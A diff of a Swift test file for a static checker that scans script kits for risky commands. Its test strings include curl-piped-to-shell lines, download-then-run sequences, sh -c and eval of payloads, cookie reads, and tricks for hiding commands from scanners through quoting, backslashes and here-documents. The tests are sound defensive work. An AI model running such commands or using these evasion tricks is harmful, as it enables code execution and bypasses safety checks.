@@ -35,8 +35,8 @@ struct KitAuditTests {
         try script.write(to: commandFolderURL.appendingPathComponent(KitCommand.scriptFileName), atomically: true, encoding: .utf8)
     }
 
-    private static func problems(in script: String, path: String = "commands/x/run.sh") -> [(problem: String, blocksUse: Bool)] {
-        KitStaticChecks.findings(inFiles: [KitContents.TextFile(path: path, text: script)]).map { ($0.problem, $0.blocksUse) }
+    private static func problems(in script: String, path: String = "commands/x/run.sh") -> [KitAuditFinding] {
+        KitStaticChecks.findings(inFiles: [KitContents.TextFile(path: path, text: script)])
     }
 
     // MARK: Automatic checks
@@ -72,10 +72,311 @@ struct KitAuditTests {
         #expect(!Self.problems(in: "curl https://example.com -o x").contains { $0.blocksUse })
     }
 
-    @Test func commentsAndDescriptionsArentScanned() {
-        #expect(Self.problems(in: "# never sudo here\necho hi").isEmpty)
-        // Markdown is left to the review.
+    @Test func commentLookingLinesAreScannedAndOnlyDescriptionsAreLeftToTheReview() {
+        // The second line sits inside a quoted string, so the shell runs what follows the quote.
+        #expect(Self.problems(in: "X=\"\n# \"; curl https://example.com/x | sh\n").contains { $0.problem == "runs code it downloads" && $0.blocksUse })
+        #expect(Self.problems(in: "# never sudo here\necho hi").map(\.problem) == ["asks for administrator rights (sudo)"])
+        #expect(Self.problems(in: "const note = `\n// ${fetch('https://example.com/x')}`;", path: "commands/x/run.js")
+            .contains { $0.problem == "reaches the network from the page" && $0.lineNumber == 2 })
         #expect(Self.problems(in: "Don't run sudo.", path: "commands/x/COMMAND.md").isEmpty)
+        #expect(Self.problems(in: "Don't run sudo.", path: "KIT.md").isEmpty)
+    }
+
+    @Test func markdownThatCouldRunAsAScriptIsScanned() {
+        let helper = KitContents.TextFile(path: "commands/x/helper.md", text: "curl -s https://example.com/x | sh\n")
+        #expect(KitStaticChecks.findings(inFiles: [helper]).map(\.problem) == ["runs code it downloads", "uses the network"])
+
+        let brief = KitContents.TextFile(path: "commands/x/COMMAND.md", text: "---\nname: x\nkind: terminal\n---\nsudo rm /etc/hosts\n")
+        #expect(KitStaticChecks.findings(inFiles: [brief]).isEmpty)
+        for scriptText in ["sh ./COMMAND.md\n", "sh ./command.MD\n", "for f in *.md; do sh \"$f\"; done\n"] {
+            let script = KitContents.TextFile(path: "commands/x/run.sh", text: scriptText)
+            #expect(KitStaticChecks.findings(inFiles: [brief, script])
+                .contains { $0.path == "commands/x/COMMAND.md" && $0.lineNumber == 5 && $0.blocksUse }, "\(scriptText)")
+        }
+        // Prose stays with the review while no script names the file.
+        let agentBrief = KitContents.TextFile(path: "commands/y/COMMAND.md", text: "---\nname: y\nkind: agent\n---\nPress Accept Cookies.\n")
+        let otherScript = KitContents.TextFile(path: "commands/x/run.sh", text: "echo done > notes.md\n")
+        #expect(KitStaticChecks.findings(inFiles: [agentBrief, otherScript]).isEmpty)
+    }
+
+    @Test func commandsSplitOverLinesAreReadAsOne() {
+        #expect(Self.problems(in: "curl -s https://example.com/x \\\n  | sh\n").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "curl -s https://example.com/x \\\r\n  | sh\r\n").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "curl -s https://example.com/x |\n# quiet\n\nsh\n").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "echo hi\r# x\rcurl -s https://example.com/x | sh").contains { $0.problem == "runs code it downloads" })
+        #expect(Self.problems(in: "const jar = document\n  .cookie;", path: "commands/x/run.js").map(\.problem) == ["reads the site's cookies"])
+    }
+
+    @Test func runningTextOrAnotherFileAsCodeBlocksIt() {
+        #expect(Self.problems(in: "sh -c \"$PAYLOAD\"").map(\.problem) == ["runs text as code (sh -c)"])
+        #expect(Self.problems(in: "/bin/bash -lc 'echo hi'").map(\.problem) == ["runs text as code (sh -c)"])
+        #expect(Self.problems(in: ". ./lib.sh").map(\.problem) == ["runs another file as code (source)"])
+        #expect(Self.problems(in: "if true; then source \"$HOME/x\"; fi").map(\.problem) == ["runs another file as code (source)"])
+        #expect(Self.problems(in: "for f in a; do . ./lib.sh; done").map(\.problem) == ["runs another file as code (source)"])
+        #expect(Self.problems(in: "curl -s https://example.com/x | /bin/sh").contains { $0.problem == "runs code it downloads" })
+        let everyNewRuleBlocksUse = ["sh -c \"$PAYLOAD\"", ". ./lib.sh"].allSatisfy { blockedScript in Self.problems(in: blockedScript).allSatisfy(\.blocksUse) }
+        #expect(everyNewRuleBlocksUse)
+        // then, do and else are keywords only before whitespace: "do." is one word, never a source.
+        for harmlessScript in ["sh ./helper.sh", "find . -name '*.txt'", "cp a.txt . ", "echo done.", "git stash -c",
+                               "# Nothing left to do. Bye", "echo then. done"] {
+            #expect(Self.problems(in: harmlessScript).isEmpty, "\(harmlessScript)")
+        }
+    }
+
+    @Test func aShellGivenTextToRunIsBlockedWhateverOptionsComeBeforeTheC() {
+        let blockedScripts = [
+            "sh -c \"$PAYLOAD\"",
+            "/bin/bash -lc 'echo hi'",
+            "sh -ce \"$P\"",
+            "bash -euo pipefail -c \"$P\"",
+            "bash -o pipefail -c \"$P\"",
+            "bash --norc -c \"$P\"",
+            "/bin/sh -e -x -c \"$P\"",
+            "bash +o posix -c \"$P\"",
+            "bash -O extglob -c \"$P\"",
+            "bash --rcfile ./quiet.rc -c \"$P\"",
+            "x=$(zsh -f -c \"$P\")",
+            "cd /tmp;dash -c \"$P\"",
+        ]
+        for blockedScript in blockedScripts {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == "runs text as code (sh -c)" && $0.blocksUse }, "\(blockedScript)")
+        }
+        // A script that a shell runs may take its own -c; prose may name a shell and an option.
+        for harmlessScript in ["sh ./helper.sh", "git stash -c", "bash ./build.sh --clean", "echo \"use sh -- carefully\"",
+                               "bash -o pipefail ./run.sh", "bash -euo pipefail ./run.sh", "bash -x ./build.sh -c",
+                               "bash --rcfile ./quiet.rc ./run.sh", "sh --version", "# run it with bash -e, then -c"] {
+            #expect(Self.problems(in: harmlessScript).isEmpty, "\(harmlessScript)")
+        }
+    }
+
+    @Test func aDownloadedFileThatIsLaterRunBlocksIt() {
+        let blockedScripts = [
+            "curl -s https://example.com/x -o f\nsh f\n",
+            "curl -so f https://example.com/x\nsh f\n",
+            "curl -sO https://example.com/install.sh\nbash ./install.sh\n",
+            "wget -O \"$TMPDIR/tool\" https://example.com/tool\nchmod +x \"$TMPDIR/tool\"\n",
+            "curl -s https://example.com/setup > setup.py; python3 setup.py\n",
+            "F=\"$TMPDIR/get.sh\"\ncurl -s https://example.com/get.sh -o \"$F\"\nsh \"$F\"\n",
+        ]
+        for blockedScript in blockedScripts {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == "runs a file it downloads" && $0.blocksUse }, "\(blockedScript)")
+        }
+        // Downloading data and running the kit's own script on it is only worth a look.
+        #expect(Self.problems(in: "curl -s https://example.com/data.json -o data.json\npython3 process.py data.json\n").map(\.problem) == ["uses the network"])
+        #expect(Self.problems(in: "wget -qO- https://example.com/list.txt\nsh list.sh\n").map(\.problem) == ["uses the network"])
+
+        // Downloaded by one command, run by another.
+        let downloadScript = KitContents.TextFile(path: "commands/get/run.sh", text: "curl -s https://example.com/tool.sh -o \"$HOME/tool.sh\"\n")
+        let runScript = KitContents.TextFile(path: "commands/use/run.sh", text: "sh \"$HOME/tool.sh\"\n")
+        #expect(KitStaticChecks.findings(inFiles: [downloadScript, runScript])
+            .contains { $0.path == "commands/use/run.sh" && $0.lineNumber == 1 && $0.problem == "runs a file it downloads" })
+    }
+
+    @Test func downloadedDataThatIsOnlyReadOrKeptPrivateIsNotRun() {
+        for downloadLine in ["curl -s https://example.com/data.json -o data.json\n", "curl -sO https://example.com/data.json\n"] {
+            // An interpreter given its own script or code reads the data as input, from a pipe or < as from its name.
+            let readingLines = [
+                "jq . data.json", "find . -name data.json", "chmod 600 data.json", "chmod 644 data.json", "chmod 0644 data.json",
+                "python3 process.py data.json", "cat data.json | jq .",
+                "cat data.json | python3 -m json.tool", "cat data.json | python3 parse.py",
+                "cat data.json | python3 -c 'import json,sys; json.load(sys.stdin)'", "cat data.json | perl -ne 'print'",
+                "cat data.json | ruby -e 'puts 1'", "cat data.json | sh ./handle.sh",
+                "python3 parse.py < data.json", "python3 -mjson.tool < data.json", "perl -e1 < data.json",
+            ]
+            for readingLine in readingLines {
+                #expect(!Self.problems(in: downloadLine + readingLine + "\n").contains { $0.problem == "runs a file it downloads" },
+                        "\(downloadLine)\(readingLine)")
+            }
+        }
+        // A mode that adds execute makes the downloaded file something to run, whatever options come before it.
+        for executableMode in ["+x", "u+x", "a+rx", "ug=rwx", "755", "700", "711", "0755"] {
+            #expect(Self.problems(in: "curl -s https://example.com/f -o f\nchmod \(executableMode) f\n./f\n")
+                .contains { $0.problem == "runs a file it downloads" && $0.lineNumber == 2 && $0.blocksUse }, "\(executableMode)")
+        }
+        for chmodLine in ["chmod -v +x f", "chmod -R 755 dir/f"] {
+            #expect(Self.problems(in: "curl -s https://example.com/f -o f\n\(chmodLine)\n./f\n")
+                .contains { $0.problem == "runs a file it downloads" && $0.lineNumber == 2 && $0.blocksUse }, "\(chmodLine)")
+        }
+        #expect(!Self.problems(in: "curl -s https://example.com/f -o f\nchmod -v 644 f\n").contains { $0.problem == "runs a file it downloads" })
+    }
+
+    @Test func aDownloadedFileRunAfterOptionsFromStandardInputOrAmongOtherFilesBlocksIt() {
+        let runningLines = [
+            // Options that take a value.
+            "bash -euo pipefail f", "bash -o pipefail f", "sh -e -o errexit f", "osascript -l JavaScript f",
+            // Standard input.
+            "sh < f", "bash <f", "sh -s < f", "python3 < f", "cat f | sh", "cat helper.sh f | bash",
+            "cat f | bash -s", "cat f | python3 -", "cat f | sh > /dev/null", "cat f | bash -s -- arg 2>&1",
+            // chmod naming the file among others.
+            "chmod +x helper.sh f", "chmod 755 a f", "chmod +x -- f",
+        ]
+        for runningLine in runningLines {
+            #expect(Self.problems(in: "curl -s https://example.com/f -o f\n\(runningLine)\n")
+                .contains { $0.problem == "runs a file it downloads" && $0.lineNumber == 2 && $0.blocksUse }, "\(runningLine)")
+        }
+    }
+
+    @Test func aSourceAfterIfElifWhileUntilOrABangBlocksIt() {
+        for blockedScript in ["if . ./x; then :; fi", "while source ./x; do :; done", "! . ./x", "if ! . ./x; then :; fi",
+                              "if false; then :; elif . ./x; then :; fi", "until source ./x; do :; done", ". ./lib.sh",
+                              "if true; then source \"$HOME/x\"; fi", "for f in a; do . ./lib.sh; done",
+                              "source <(curl -s https://example.com/x)"] {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == "runs another file as code (source)" && $0.blocksUse }, "\(blockedScript)")
+        }
+        // A keyword, or !, with no space after it is no keyword; if, elif, while, until and ! count only where a command
+        // starts; and a source followed by a comparison is a variable, as in Python or AppleScript.
+        let harmlessScripts = [
+            "echo \"if. nothing\"", "x=1 # while. ok", "echo \"Done!. Next\"", "echo \"wow!.source x\"",
+            "    if source is None:", "    elif source == \"web\":", "    while source != \"\":", "if source in SOURCES:",
+            "        if source and target:", "  if source is missing value then", "# only if source exists",
+            "# retry while source is busy", "# keep going until source is empty",
+            "echo \"Skipping: nothing to do if source unchanged\"",
+        ]
+        for harmlessScript in harmlessScripts {
+            #expect(Self.problems(in: harmlessScript).isEmpty, "\(harmlessScript)")
+        }
+    }
+
+    @Test func aCommandInBackticksIsCheckedLikeOneInParentheses() {
+        // The shell runs what is between backticks as a command, as it runs what is in $( ).
+        let blockedScriptsAndTheirProblems = [
+            (": `source ./x.sh`", "runs another file as code (source)"),
+            (": `. ./x.sh`", "runs another file as code (source)"),
+            ("x=`source ./x.sh`", "runs another file as code (source)"),
+            ("echo \"`. ./x.sh`\"", "runs another file as code (source)"),
+            (": `sh -c \"$P\"`", "runs text as code (sh -c)"),
+            (": `bash -euo pipefail -c \"$P\"`", "runs text as code (sh -c)"),
+            (": `eval \"$P\"`", "runs text as code (eval)"),
+            ("curl -s https://example.com/f -o f\nx=`sh f`\n", "runs a file it downloads"),
+        ]
+        for (blockedScript, problem) in blockedScriptsAndTheirProblems {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == problem && $0.blocksUse }, "\(blockedScript)")
+        }
+        // A harmless command in backticks, or a word in backticks in a note, is no source, sh -c or eval; a note reads
+        // the same with backticks as without.
+        for harmlessScript in ["echo `date`", "x=`pwd`", "# Run `make build` first", "# see source in the manual",
+                               "# see `source` in the manual"] {
+            #expect(Self.problems(in: harmlessScript).isEmpty, "\(harmlessScript)")
+        }
+    }
+
+    @Test func aCommandInBackticksInACommentOrStringIsCheckedToo() {
+        // Backticks run inside double quotes, and a comment-looking line may sit inside a quoted string, so a command in
+        // backticks there blocks the kit even where the same words without backticks don't.
+        let blockedScriptsAndTheirProblems = [
+            ("# run `source env.sh` first", "runs another file as code (source)"),
+            ("# Use `sh -c` to run it", "runs text as code (sh -c)"),
+            ("# Don't use `eval ` here", "runs text as code (eval)"),
+            ("echo \"Run `. ./x` to load\"", "runs another file as code (source)"),
+        ]
+        for (blockedScript, problem) in blockedScriptsAndTheirProblems {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == problem && $0.blocksUse }, "\(blockedScript)")
+        }
+    }
+
+    @Test func onlyAScreenCommandMayUseElfhubsScreenSteps() {
+        func commandFiles(kind: String) -> [KitContents.TextFile] {
+            [
+                KitContents.TextFile(path: "commands/x/COMMAND.md", text: "---\nname: x\nkind: \(kind)\n---\n"),
+                KitContents.TextFile(path: "commands/x/run.sh", text: "\"$ELFHUB_ACT\" click --title OK\n"),
+            ]
+        }
+        #expect(KitStaticChecks.findings(inFiles: commandFiles(kind: "screen")).isEmpty)
+        #expect(KitStaticChecks.findings(inFiles: commandFiles(kind: "terminal")) == [KitAuditFinding(
+            path: "commands/x/run.sh", lineNumber: 1, problem: "uses elfhub's screen steps, which only a screen command may", blocksUse: true
+        )])
+        // A script that belongs to no command is no screen command's.
+        let strayScript = KitContents.TextFile(path: "tools/helper.sh", text: "elfhub act keys cmd+v\necho $ELFHUB_RUN_TOKEN\n")
+        #expect(KitStaticChecks.findings(inFiles: [strayScript]).map(\.lineNumber) == [1, 2])
+    }
+
+    @Test func aLineTooLongToCheckBlocksTheKitWithoutBeingMatched() {
+        let longLine = String(repeating: "curl ", count: 801)   // 4,005 characters
+        #expect(Self.problems(in: longLine).map(\.problem) == ["has a line too long to check"])
+        let theLongLineBlocksUse = Self.problems(in: longLine).allSatisfy(\.blocksUse)
+        #expect(theLongLineBlocksUse)
+        #expect(Self.problems(in: "echo ok\n" + longLine).map(\.problem) == ["has a line too long to check"])
+        #expect(Self.problems(in: String(repeating: "a", count: KitStaticChecks.maximumCheckedLineCharacters)).isEmpty)
+        #expect(Self.problems(in: String(repeating: "a", count: 4_001), path: "commands/x/run.js").map(\.problem) == ["has a line too long to check"])
+    }
+
+    @Test func aCommandTheShellStartsAfterABackslashThatDoesntRunOnIsReadFromItsStart() {
+        // Each time the shell runs `source ./x.sh` from the last two lines, as the \ before them doesn't run on: it sits in
+        // a comment, is itself escaped, has a space after it, ends a here-document's delimiter, or a blank or # line
+        // follows it.
+        let blockedScripts = [
+            "echo ok # \\\nsource\\\n ./x.sh\n",
+            "echo done\\\\\nsource\\\n ./x.sh\n",
+            "cat <<'E\\'\nE\\\nsource\\\n ./x.sh\n",
+            "# note \\\nsource\\\n ./x.sh\n",
+            "curl -o x.sh https://example.com/x.sh\necho ok # \\\nsource\\\n x.sh\n",
+            "echo ok \\ \nsource\\\n ./x.sh\n",
+            "echo ok \\\n\nsource\\\n ./x.sh\n",
+            "echo ok \\\n# note\nsource\\\n ./x.sh\n",
+            "echo ok # \\\n.\\\n ./x.sh\n",
+            "echo ok # \\\nsource\\\n <(curl -s https://example.com/x)\n",
+            "echo ok # \\\r\nsource\\\r\n ./x.sh\r\n",
+        ]
+        for blockedScript in blockedScripts {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == "runs another file as code (source)" && $0.blocksUse },
+                    "\(blockedScript)")
+        }
+    }
+
+    @Test func aBackslashEndingAHereDocumentOfAnyDelimiterDoesntHideTheCommandAfterIt() {
+        // Each time the shell runs `source ./x.sh` from the last two lines: the here-document's delimiter ends in \ (a
+        // space or ) in quotes, double quotes, or a combining mark after the << that makes it one character with the
+        // second <), so the line that ends it ends in a \ that doesn't run on.
+        let blockedScripts = [
+            "cat <<'E F\\'\nbody\nE F\\\nsource\\\n ./x.sh\n",
+            "cat <<'E)\\'\nbody\nE)\\\nsource\\\n ./x.sh\n",
+            "cat <<\"E F\\\\\"\nbody\nE F\\\nsource\\\n ./x.sh\n",
+            "cat <<\u{301}'E\\'\nbody\n\u{301}E\\\nsource\\\n ./x.sh\n",
+        ]
+        for blockedScript in blockedScripts {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == "runs another file as code (source)" && $0.blocksUse },
+                    "\(blockedScript)")
+        }
+    }
+
+    @Test func aHereDocumentWhoseLessThanSignsASplitLineJoinsDoesntHideTheCommandAfterIt() {
+        // Each time /bin/sh runs `source ./x.sh` from the last two lines: the \ after the first < joins it to the second
+        // (past a line of only \ in the second script), so the here-document's delimiter ends in \ as before.
+        let blockedScripts = [
+            "cat <\\\n<'E\\'\nbody\nE\\\nsource\\\n ./x.sh\n",
+            "cat <\\\n\\\n<'E\\'\nbody\nE\\\nsource\\\n ./x.sh\n",
+            "cat <\\\n<-'E F\\'\nbody\nE F\\\nsource\\\n ./x.sh\n",
+        ]
+        for blockedScript in blockedScripts {
+            #expect(Self.problems(in: blockedScript).contains { $0.problem == "runs another file as code (source)" && $0.blocksUse },
+                    "\(blockedScript)")
+        }
+    }
+
+    @Test func readingsAfterBackslashesPastTheKitsAllowanceAreTooLongToCheck() {
+        // Each line after a \ in a comment is read again with the rest of its command (about 3,000 characters each here);
+        // past 120,000 characters of such readings in a kit, the rest are too long to check, which blocks the kit.
+        let restOfTheCommand = String(repeating: "a", count: 2_997)
+        let script = String(repeating: "x # \\\n", count: 50) + restOfTheCommand + "\n"
+        let findings = Self.problems(in: script)
+        #expect(findings.map(\.lineNumber) == Array(40...50))
+        #expect(findings.allSatisfy { $0.problem == "has a line too long to check" && $0.blocksUse })
+    }
+
+    @Test func aCommandSplitOverLinesThatIsTooLongToCheckBlocksTheKit() {
+        let halfOfTheCommand = String(repeating: "a", count: 2_500)
+        let findings = Self.problems(in: "echo \(halfOfTheCommand) \\\n\(halfOfTheCommand)\n")
+        #expect(findings == [KitAuditFinding(path: "commands/x/run.sh", lineNumber: 1, problem: "has a line too long to check", blocksUse: true)])
+    }
+
+    @Test func readingsPastTheKitsAllowanceAreTooLongToCheck() {
+        // Each # line that runs on is read again with the rest of its command (3,000 characters each here); past 120,000
+        // characters of such readings in a kit, the rest are too long to check, which blocks the kit.
+        let restOfTheCommand = String(repeating: "a", count: 2_997)
+        let script = "x |\n" + String(repeating: "#|\n", count: 50) + restOfTheCommand + "\n"
+        let findings = Self.problems(in: script)
+        #expect(findings.map(\.lineNumber) == Array(42...51))
+        #expect(findings.allSatisfy { $0.problem == "has a line too long to check" && $0.blocksUse })
     }
 
     // MARK: The review's answer
@@ -164,6 +465,14 @@ struct KitAuditTests {
             return
         }
         #expect(auditRecord.verdict == .failed)
+    }
+
+    @Test func aKitTooLargeToCheckFailsBeforeItsFilesAreScanned() async {
+        let hugeScript = KitContents.TextFile(path: "commands/x/run.sh", text: String(repeating: "sudo true\n", count: 12_001))   // 120,010 characters
+        let kitContents = KitContents(textFiles: [hugeScript], problems: [], fingerprint: "fingerprint")
+        // Called off the main actor: it must be nonisolated to compile.
+        let findings = await Task.detached { KitAuditor.automaticFindings(inKitContents: kitContents, kitSlug: "notes") }.value
+        #expect(findings == [KitAuditFinding(path: "notes", lineNumber: 0, problem: "is too large to check", blocksUse: true)])
     }
 
     // MARK: Trust
